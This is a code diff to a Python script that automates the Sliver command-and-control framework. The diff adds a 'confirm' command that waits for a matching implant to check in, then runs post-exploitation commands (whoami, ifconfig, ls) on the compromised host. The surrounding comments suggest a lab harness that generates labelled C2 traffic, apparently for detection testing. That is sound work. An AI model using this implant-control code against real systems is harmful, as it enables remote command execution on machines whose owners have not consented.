@@ -15,6 +15,8 @@ import os
 import re
 import sys
 import tempfile
+import time
+from types import SimpleNamespace
 
 # C2 (reverse) listener bind host == operator/LHOST == sear.
 LISTENER_HOST = "10.10.20.20"
@@ -63,6 +65,16 @@ def pick_beacon(items, name, run_start):
 
 def redact(d):
     return {k: v for k, v in d.items() if k in ALLOWED}
+
+
+def confirm_logic(items, name, run_start):
+    """Decide check-in from the merged beacon+session list. A beacon/session is
+    ours only if its name matches AND it first contacted at/after this run start
+    (so a stale same-name implant from a prior run does not count)."""
+    hit = pick_beacon(items, name, run_start)
+    if hit is None:
+        return {"checked_in": False, "id": None}
+    return {"checked_in": True, "id": getattr(hit, "id", None)}
 
 
 # --------------------------------------------------------------------------- #
@@ -153,6 +165,68 @@ async def _prep(args):
     print(json.dumps(redact(out)))
 
 
+async def _collect(client):
+    """Merge live beacons and sessions into adapter objects pick_beacon consumes
+    (.name, .first_contact, .id, .kind). An mTLS implant may register as a
+    session rather than a beacon, so both collections are polled."""
+    items = []
+    for b in await client.beacons():
+        items.append(SimpleNamespace(name=b.Name, first_contact=b.FirstContact,
+                                     id=b.ID, kind="beacon"))
+    for s in await client.sessions():
+        items.append(SimpleNamespace(name=s.Name, first_contact=s.FirstContact,
+                                     id=s.ID, kind="session"))
+    return items
+
+
+async def _post_ex(client, item):
+    """Best-effort post-exploitation (whoami/ifconfig/ls) to generate C2 task
+    traffic. tasks_ok is recorded but does NOT gate success (checked_in only)."""
+    try:
+        if getattr(item, "kind", None) == "session":
+            interactive = await client.interact_session(item.id)
+        else:
+            interactive = await client.interact_beacon(item.id)
+        if interactive is None:
+            return False
+        await interactive.ifconfig()
+        await interactive.ls(".")
+        await interactive.execute("whoami", [], True)
+        return True
+    except Exception:
+        return False
+
+
+async def _confirm(args):
+    from sliver import SliverClient, SliverClientConfig
+
+    config = SliverClientConfig.parse_config_file(os.environ.get("SLIVER_CFG", DEFAULT_CFG))
+    client = SliverClient(config)
+    await client.connect()
+
+    decision = {"checked_in": False, "id": None}
+    matched = None
+    deadline = time.time() + args.timeout
+    while time.time() < deadline:
+        items = await _collect(client)
+        decision = confirm_logic(items, args.name, args.run_start)
+        if decision["checked_in"]:
+            matched = next((it for it in items
+                            if getattr(it, "id", None) == decision["id"]), None)
+            break
+        await asyncio.sleep(3)
+
+    tasks_ok = False
+    if decision["checked_in"] and matched is not None:
+        tasks_ok = await _post_ex(client, matched)
+        # dwell a number of beacon intervals so the positive C2 window is populated
+        await asyncio.sleep(max(0, args.dwell) * 8)
+
+    print(json.dumps(redact({"checked_in": decision["checked_in"],
+                             "id": decision["id"], "tasks_ok": tasks_ok})))
+    return decision["checked_in"]
+
+
 def _build_parser():
     p = argparse.ArgumentParser(prog="sliver_c2.py")
     sub = p.add_subparsers(dest="cmd", required=True)
@@ -162,6 +236,12 @@ def _build_parser():
     pp.add_argument("--name", required=True)
     pp.add_argument("--run-id", dest="run_id", required=True)
     pp.add_argument("--target-ip", dest="target_ip", required=True)
+    cp = sub.add_parser("confirm")
+    cp.add_argument("--name", required=True)
+    cp.add_argument("--run-id", dest="run_id", required=True)
+    cp.add_argument("--timeout", type=int, default=120)
+    cp.add_argument("--run-start", dest="run_start", type=float, required=True)
+    cp.add_argument("--dwell", type=int, default=3)
     return p
 
 
@@ -176,6 +256,16 @@ def main(argv=None):
                 import traceback
                 traceback.print_exc()
             sys.exit(2)
+    elif args.cmd == "confirm":
+        try:
+            ok = asyncio.run(_confirm(args))
+        except Exception as e:  # never echo cfg/cert/key/implant bytes
+            sys.stderr.write("confirm failed: %s\n" % type(e).__name__)
+            if os.environ.get("SLIVER_DEBUG"):
+                import traceback
+                traceback.print_exc()
+            sys.exit(2)
+        sys.exit(0 if ok else 1)
     else:
         sys.stderr.write("unknown cmd\n")
         sys.exit(2)
